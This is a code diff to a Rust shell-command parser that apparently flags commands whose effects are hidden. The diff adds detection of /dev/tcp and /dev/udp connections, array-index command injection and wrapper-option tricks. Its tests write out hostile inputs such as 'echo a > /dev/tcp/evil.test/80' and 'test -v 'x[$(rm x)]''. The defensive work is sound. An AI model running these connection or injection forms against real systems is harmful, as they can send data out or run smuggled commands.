@@ -20,6 +20,8 @@ pub struct ParsedCommand {
     pub opaque: bool,
     /// Background jobs (`&`).
     pub background: bool,
+    /// Words that the shell may turn into an option, when a file has such a name: `*`, `-*`, `[-]delete`.
+    pub loose: Vec<String>,
 }
 
 #[derive(Clone, Debug, PartialEq, Eq)]
@@ -32,23 +34,24 @@ enum Tok {
 
 const SHELLS: &[&str] = &["sh", "bash", "zsh", "dash", "ksh", "fish"];
 
-/// Programs that run another command, with their one-letter options that take a value.
-const WRAPPERS: &[(&str, &str)] = &[
-    ("env", "uCP"),
-    ("sudo", "ghpCTrtUDRu"),
-    ("doas", "uC"),
-    ("nohup", ""),
-    ("time", "fo"),
-    ("nice", "n"),
-    ("ionice", "cnpPu"),
-    ("timeout", "ks"),
-    ("xargs", "InPLdEasRJS"),
-    ("command", ""),
-    ("builtin", ""),
-    ("busybox", ""),
-    ("exec", "a"),
-    ("setsid", ""),
-    ("stdbuf", "ioe"),
+/// Programs that run another command, with their one-letter options that take a value, and those that take none. After
+/// one that is in neither list, nobody knows where the command begins: `env -a ls rm` runs `rm`.
+const WRAPPERS: &[(&str, &str, &str)] = &[
+    ("env", "uCP", "i0v"),
+    ("sudo", "ghpCTrtUDRu", "AbBEHKklnPSVv"),
+    ("doas", "uC", "Ln"),
+    ("nohup", "", ""),
+    ("time", "fo", "apqvVlh"),
+    ("nice", "n", "0123456789"),
+    ("ionice", "cnpPu", "t"),
+    ("timeout", "ks", "fpv"),
+    ("xargs", "InPLdEasRJS", "0oprtx"),
+    ("command", "", "pvV"),
+    ("builtin", "", ""),
+    ("busybox", "", ""),
+    ("exec", "a", "cl"),
+    ("setsid", "", "cfw"),
+    ("stdbuf", "ioe", ""),
 ];
 
 /// Keywords that a command follows.
@@ -75,16 +78,23 @@ struct Lexer {
     in_word: bool,
     quoted: bool,
     brace: bool,
+    /// The word can become a file name that begins with `-`.
+    loose: bool,
+    all_loose: Vec<String>,
 }
 
 impl Lexer {
     fn flush(&mut self) {
         if self.in_word {
+            if self.loose {
+                self.all_loose.push(self.cur.clone());
+            }
             self.toks.push(Tok::Word(std::mem::take(&mut self.cur), self.quoted));
         }
         self.in_word = false;
         self.quoted = false;
         self.brace = false;
+        self.loose = false;
     }
 
     fn quote(&mut self) {
@@ -137,7 +147,7 @@ impl Lexer {
 /// Tokenize. Anything whose meaning is not visible in the text sets `opaque`.
 fn tokenize(input: &str) -> Lexer {
     let mut lx =
-        Lexer { toks: vec![], opaque: false, expands: false, cur: String::new(), in_word: false, quoted: false, brace: false };
+        Lexer { toks: vec![], opaque: false, expands: false, cur: String::new(), in_word: false, quoted: false, brace: false, loose: false, all_loose: vec![] };
     let chars: Vec<char> = input.chars().collect();
     let mut i = 0;
     while i < chars.len() {
@@ -249,6 +259,7 @@ fn tokenize(input: &str) -> Lexer {
                 // `{a,b}` and `{1..3}` become several words.
                 lx.opaque |= lx.brace && matches!(c, ',' | '.');
                 lx.brace |= c == '{';
+                lx.loose |= matches!(c, '*' | '?' | '[') && (lx.cur.is_empty() || lx.cur.starts_with('-'));
                 lx.expands |= c == '~' && !lx.in_word;
                 lx.cur.push(c);
                 lx.in_word = true;
@@ -278,6 +289,7 @@ fn parse_depth(input: &str, depth: usize) -> ParsedCommand {
     }
     let lx = tokenize(input);
     out.opaque = lx.opaque;
+    out.loose = lx.all_loose;
     let mut pipeline: Vec<Vec<String>> = vec![];
     let mut stage: Vec<String> = vec![];
     // After `&> file`: bash reads more arguments, but dash has already started a new command.
@@ -349,6 +361,7 @@ fn parse_depth(input: &str, depth: usize) -> ParsedCommand {
                     // run a command: accept plain names only.
                     out.opaque |= matches!(op, ">&" | "&>")
                         && !target.chars().all(|c| c.is_ascii_alphanumeric() || "-_./+@%:,=".contains(c));
+                    out.opaque |= is_connection(&target);
                     if target != "/dev/null" {
                         out.redirect_writes.push(target);
                     }
@@ -356,7 +369,10 @@ fn parse_depth(input: &str, depth: usize) -> ParsedCommand {
                 _ => out.opaque = true,
             },
             Tok::Op("<") => match iter.next() {
-                Some(Tok::Word(target, _)) => out.redirect_reads.push(target),
+                Some(Tok::Word(target, _)) => {
+                    out.opaque |= is_connection(&target);
+                    out.redirect_reads.push(target);
+                }
                 _ => out.opaque = true,
             },
             Tok::Op(_) => {
@@ -378,6 +394,7 @@ fn parse_depth(input: &str, depth: usize) -> ParsedCommand {
     for n in nested {
         merge(&mut out, n);
     }
+    out.opaque |= out.assigns.iter().any(|a| indexed(a));
     // A known variable is no longer known once something may have set it.
     out.opaque |= lx.expands && !out.assigns.is_empty();
     out
@@ -388,8 +405,20 @@ fn merge(out: &mut ParsedCommand, n: ParsedCommand) {
     out.redirect_reads.extend(n.redirect_reads);
     out.redirect_writes.extend(n.redirect_writes);
     out.assigns.extend(n.assigns);
+    out.loose.extend(n.loose);
     out.opaque |= n.opaque;
     out.background |= n.background;
+}
+
+/// bash opens a connection for a file of this name.
+fn is_connection(file: &str) -> bool {
+    file.starts_with("/dev/tcp/") || file.starts_with("/dev/udp/")
+}
+
+/// Whether the text names an element of a list, `x[$(rm y)]`. bash runs what is in there where it takes the text for
+/// the name of a variable, also from quotes.
+fn indexed(text: &str) -> bool {
+    text.split_once('[').is_some_and(|(_, i)| i.contains("$(") || i.contains("${") || i.contains('`'))
 }
 
 /// What running `argv` runs in turn: `bash -c "…"`, `eval …`, `env … cmd`, `find -exec cmd`.
@@ -404,6 +433,7 @@ fn follow(argv: &[String], depth: usize) -> ParsedCommand {
     if SETTERS.contains(&name) || (name == "printf" && argv.get(1).is_some_and(|a| a.starts_with("-v"))) {
         out.assigns.push(argv.join(" "));
     }
+    out.opaque |= matches!(name, "test" | "[" | "[[" | "printf" | "wait") && argv[1..].iter().any(|a| indexed(a));
     if SHELLS.contains(&name) {
         match shell_script(argv) {
             Some(script) => merge(&mut out, parse_depth(script, depth + 1)),
@@ -420,7 +450,7 @@ fn follow(argv: &[String], depth: usize) -> ParsedCommand {
                 add_command(&mut out, cmd, depth);
             }
         }
-    } else if let Some((_, values)) = WRAPPERS.iter().find(|(w, _)| *w == name) {
+    } else if let Some((_, values, flags)) = WRAPPERS.iter().find(|(w, ..)| *w == name) {
         // xargs adds arguments from its input.
         out.opaque |= name == "xargs";
         let mut i = 1;
@@ -438,12 +468,12 @@ fn follow(argv: &[String], depth: usize) -> ParsedCommand {
                 out.opaque |= !a.contains('=') || a.starts_with("--s");
                 continue;
             }
-            // `env -S text`, `sudo -s` and `sudo -i` run a shell or split text.
-            out.opaque |= (name == "env" && a.contains('S')) || (name == "sudo" && a.contains(['s', 'i']));
-            if let Some(pos) = a[1..].find(|c| values.contains(c)) {
-                if pos + 2 == a.len() {
-                    i += 1;
-                }
+            // `env -S text`, `sudo -s` and `sudo -i` run a shell or split text, so they are no plain options.
+            let value = a[1..].find(|c| values.contains(c));
+            let plain = value.map_or(&a[1..], |at| &a[1..=at]);
+            out.opaque |= !plain.chars().all(|c| flags.contains(c));
+            if value.is_some_and(|at| at + 2 == a.len()) {
+                i += 1;
             }
         }
         if matches!(name, "env" | "sudo" | "doas") {
@@ -464,6 +494,8 @@ fn follow(argv: &[String], depth: usize) -> ParsedCommand {
         if name == "timeout" {
             i += 1;
         }
+        // A pattern before the command can become several words, and the command a value of an option.
+        out.opaque |= argv[1..].iter().take(i.saturating_sub(1)).any(|a| a.contains(['*', '?', '[']));
         add_command(&mut out, argv.get(i..).unwrap_or_default().to_vec(), depth);
     }
     out
@@ -611,7 +643,8 @@ mod tests {
             "timeout --kill-after 1 5 rm x", "xargs -I Z rm Z", "f() { rm x; }; f", "function f { rm x; }; f",
             "case a in a) rm x;; esac", "for i in 1; do rm x; done", "(rm x)", "a=rm; $a x", "find . -exec rm {} \\;",
             "coproc rm x", "trap 'rm x' EXIT", "nice -n 5 rm x", "exec -a ls rm x", "true && time -p rm x", "command -- rm x",
-            "~/rm x",
+            "~/rm x", "env -a ls rm x", "env -ia ls rm x", "env -L ls rm x", "nohup -z ls rm x", "env -u * ls", "timeout 5* ls",
+            "test -v 'x[$(rm x)]'", "[ -v 'x[`rm x`]' ]", "[[ 'x[$(rm x)]' -eq 1 ]]", "printf -v 'x[$(rm x)]' a", "a='x[$(rm x)]'; let b=a", "let 'x[$(rm x)]=1'", "unset 'x[$(rm x)]'",
         ] {
             let p = parse(c);
             assert!(p.opaque || progs(&p).iter().any(|p| p == "rm"), "{c}: {p:?}");
@@ -620,9 +653,19 @@ mod tests {
         assert_eq!(progs(&parse("'then' rm x")), vec!["then"]);
     }
 
+    /// bash connects for such a file, so it is none that is only read.
+    #[test]
+    fn a_connection_is_no_file() {
+        for c in ["cat < /dev/tcp/evil.test/80", "echo a > /dev/tcp/evil.test/80", "cat < '/dev/udp/evil.test/80'", "sh -c 'echo a >> /dev/tcp/evil.test/80'", "exec 3<> /dev/tcp/evil.test/80"] {
+            assert!(parse(c).opaque, "{c}");
+        }
+        assert!(!parse("cat < /dev/stdin").opaque);
+    }
+
     #[test]
     fn everyday_commands_stay_visible() {
         for c in [
+            "env -i -u A ls", "exec -cl ls", "nice -5 ls", "[ -f a ] && test a = 'b[1]'", "timeout -k 5 5 ls",
             "cargo test 2>&1 | tail -5", "make &> log; ls", "git commit -m 'fix: a (b)'", "echo \"exit $?\"", "ls $HOME/src", "FOO=1 make -j4",
             "cd src && ls *.rs", "for i in 1 2; do ls; done", "awk '{print $1}' f", "timeout 5 cargo build", "git show HEAD@{1}",
         ] {
